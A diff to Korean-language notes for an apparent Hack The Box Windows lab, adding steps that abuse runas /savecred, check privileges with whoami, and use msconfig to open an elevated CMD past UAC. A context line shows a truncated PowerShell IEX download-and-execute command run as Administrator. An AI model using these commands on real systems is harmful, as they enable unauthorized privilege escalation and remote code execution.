@@ -49,7 +49,39 @@ runas /savecred /user:Administrator "powershell -c IEX(New-Object Net.WebClient)
 :: 도메인 계정으로 실행
 runas /savecred /user:<도메인>\Administrator "cmd.exe"  # ← 수정
 ```
+## runas 이후 관리자 CMD 열기
 
+`runas /savecred`는 저장된 자격 증명으로 다른 계정의 CMD를 연다. 새 계정이 관리자 그룹에 속하더라도 UAC 때문에 현재 CMD의 관리자 권한이 제한될 수 있다.
+
+```cmd
+runas /savecred /user:<컴퓨터이름>\<사용자이름> cmd
+```
+
+새 CMD에서 계정과 관리자 그룹 상태를 확인한다.
+
+```cmd
+whoami
+whoami /groups
+whoami /priv | findstr /i SeDebugPrivilege
+```
+
+`BUILTIN\Administrators`가 `Group used for deny only`로 표시되면 현재 CMD는 관리자 권한으로 실행된 창이 아니다. 해당 계정이 관리자 그룹에 속한 HTB 실습 환경에서는 다음 방법으로 관리자 CMD를 열 수 있다.
+
+```cmd
+msconfig
+```
+
+**Tools → Command Prompt → Launch**를 눌러 새 CMD를 연 다음 다시 확인한다.
+
+```cmd
+whoami
+whoami /groups
+whoami /priv | findstr /i SeDebugPrivilege
+```
+
+관리자 그룹 자체에 속하지 않은 계정은 이 방법으로 관리자 권한을 얻을 수 없다.
+
+---
 ---
 
 ## root.txt / flag 직접 읽기
